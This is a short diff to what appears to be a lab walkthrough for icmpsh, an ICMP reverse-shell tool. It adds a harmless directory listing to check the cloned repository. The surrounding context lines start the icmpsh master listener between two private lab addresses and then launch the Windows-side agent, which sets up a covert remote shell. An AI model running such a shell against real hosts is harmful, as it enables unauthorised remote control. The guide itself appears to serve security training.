@@ -562,7 +562,11 @@ cd ~/icmpsh
 ```
 sudo python3 icmpsh_m.py 10.0.17.25 10.0.17.50
 ```
+* Verify the clone
 
+```
+ls ~/icmpsh
+```
 8. Back on Windows launch the `secondary`:
 * In the `C:\lab` path in command prompt type:
 ```
